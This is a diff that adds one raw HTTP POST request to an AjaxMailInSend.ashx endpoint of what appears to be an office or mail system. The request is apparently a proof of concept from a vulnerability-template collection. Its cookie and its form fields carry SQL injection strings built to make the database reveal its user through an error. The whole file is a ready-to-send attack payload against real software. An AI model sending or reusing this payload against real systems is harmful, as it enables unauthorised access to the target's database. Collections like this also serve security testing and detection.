@@ -1,0 +1,7 @@
+POST /m/Dingding/Ajax/AjaxMailInSend.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 69
+Cookie: UserCookie={"empId":"' and 1/user--"}
+
+action=getEmpAndImg&data={"name": "' 1>user--","emplId":"' 1>user--"}
